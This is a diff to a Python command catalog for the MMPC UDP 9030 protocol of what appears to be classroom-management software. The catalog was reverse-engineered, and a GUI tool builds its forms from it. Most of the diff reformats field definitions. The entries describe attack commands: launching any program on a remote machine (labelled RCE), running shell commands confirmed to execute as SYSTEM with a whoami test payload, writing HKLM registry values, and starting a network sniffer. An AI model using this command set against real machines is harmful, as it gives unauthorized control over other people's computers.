@@ -2,7 +2,8 @@
 """MMPC UDP 9030 命令目录（19 条，来自静态逆向与现场回归）。
 
 字段: type/desc/risk/fields/replies/warn
-fields 为 [name, default, help, required] 四元组，GUI 据此自动生成表单。
+fields 为 dict 列表：{"name", "type", "default", "hint", "required"}，
+type ∈ str/int/bool/choice（choice 另带 "choices"）；GUI 据此自动生成表单。
 """
 from __future__ import annotations
 
@@ -33,8 +34,20 @@ COMMANDS = [
         "desc": "写入 MMPC 内部 teaIp/stuIp（不改学生端连接目标）",
         "risk": "低",
         "fields": [
-            ["teaIp", "10.0.0.1", "教师机 IP", True],
-            ["stuIp", "10.0.0.2", "学生机 IP", True]
+            {
+                "name": "teaIp",
+                "type": "str",
+                "default": "10.0.0.1",
+                "hint": "教师机 IP",
+                "required": True
+            },
+            {
+                "name": "stuIp",
+                "type": "str",
+                "default": "10.0.0.2",
+                "hint": "学生机 IP",
+                "required": True
+            }
         ],
         "replies": False
     },
@@ -58,9 +71,27 @@ COMMANDS = [
         "warn": "实测：64 位系统会去找 x64\\LISSNetInfoSniffer.exe，但安装包只带 x86\\ 版本，MMPC 日志报 CreateProcess failed. error code = 2（文件不存在）。",
         "risk": "中",
         "fields": [
-            ["ip", "10.0.0.2", "嗅探目标 IP", True],
-            ["mac", "AA-BB-CC-DD-EE-FF", "MAC", False],
-            ["filepath", "C:\\oe_lissnet.txt", "输出文件路径", False]
+            {
+                "name": "ip",
+                "type": "str",
+                "default": "10.0.0.2",
+                "hint": "嗅探目标 IP",
+                "required": True
+            },
+            {
+                "name": "mac",
+                "type": "str",
+                "default": "AA-BB-CC-DD-EE-FF",
+                "hint": "MAC",
+                "required": False
+            },
+            {
+                "name": "filepath",
+                "type": "str",
+                "default": "C:\\oe_lissnet.txt",
+                "hint": "输出文件路径",
+                "required": False
+            }
         ],
         "replies": False
     },
@@ -90,8 +121,22 @@ COMMANDS = [
         "desc": "VDI/KVM 会话控制（需 assist + desktop 两个字段）",
         "risk": "中",
         "fields": [
-            ["assist", "1", "assist 值", True],
-            ["desktop", "1", "desktop 值", True]
+            {
+                "name": "assist",
+                "type": "choice",
+                "default": "1",
+                "hint": "assist 值",
+                "choices": ["0", "1"],
+                "required": True
+            },
+            {
+                "name": "desktop",
+                "type": "choice",
+                "default": "1",
+                "hint": "desktop 值",
+                "choices": ["0", "1"],
+                "required": True
+            }
         ],
         "replies": False
     },
@@ -99,7 +144,15 @@ COMMANDS = [
         "type": "regedit-broadcast",
         "desc": "写 HKLM\\SOFTWARE\\OCloud\\Broadcasting（REG_DWORD）",
         "risk": "高",
-        "fields": [["broadcast", "1", "数值（0/1）", True]],
+        "fields": [
+            {
+                "name": "broadcast",
+                "type": "int",
+                "default": 1,
+                "hint": "数值（0/1）",
+                "required": True
+            }
+        ],
         "replies": False
     },
     {
@@ -107,7 +160,13 @@ COMMANDS = [
         "desc": "以登录用户身份启动任意程序（RCE，winsta0\\default）",
         "risk": "高",
         "fields": [
-            ["exePath", "C:\\Windows\\System32\\calc.exe", "可执行文件完整路径", True]
+            {
+                "name": "exePath",
+                "type": "str",
+                "default": "C:\\Windows\\System32\\calc.exe",
+                "hint": "可执行文件完整路径",
+                "required": True
+            }
         ],
         "replies": False
     },
@@ -124,12 +183,13 @@ COMMANDS = [
         "warn": "实测无效：6 种格式（含 / 分隔 8 段）都没改变系统时间。静态推断该分支把 type 字符串当成 time 传入，或 SetLocalTime 因权限静默失败。不要依赖此命令。",
         "risk": "高",
         "fields": [
-            [
-                "time",
-                "2026/11/16/0/00/53/52/0",
-                "静态期望格式：年/月/日/星期/时/分/秒/毫秒（实测仍可能无效）",
-                True
-            ]
+            {
+                "name": "time",
+                "type": "str",
+                "default": "2026/11/16/0/00/53/52/0",
+                "hint": "静态期望格式：年/月/日/星期/时/分/秒/毫秒（实测仍可能无效）",
+                "required": True
+            }
         ],
         "replies": False
     },
@@ -162,13 +222,20 @@ COMMANDS = [
         "warn": "实测生效：marker 内 whoami = nt authority\\system；kill3.bat 落在安装目录；Win10+ 上 cmd1/kill1.bat 无效。",
         "risk": "极高",
         "fields": [
-            [
-                "cmd3",
-                "echo OK> C:\\oe_test_9030.txt & whoami>> C:\\oe_test_9030.txt",
-                "cmd3（Win10+ 生效）",
-                True
-            ],
-            ["cmd1", "", "cmd1（仅 Win7/8 生效，可留空）", False]
+            {
+                "name": "cmd3",
+                "type": "str",
+                "default": "echo OK> C:\\oe_test_9030.txt & whoami>> C:\\oe_test_9030.txt",
+                "hint": "cmd3（Win10+ 生效）",
+                "required": True
+            },
+            {
+                "name": "cmd1",
+                "type": "str",
+                "default": "",
+                "hint": "cmd1（仅 Win7/8 生效，可留空）",
+                "required": False
+            }
         ],
         "replies": False
     }
@@ -179,10 +246,6 @@ CMD_BY_TYPE = {c["type"]: c for c in COMMANDS}
 
 def get(type_name):
     return CMD_BY_TYPE.get(type_name)
-
-
-def payload_length(blob):
-    return len(blob)
 
 
 # --------------------------------------------------------------------------
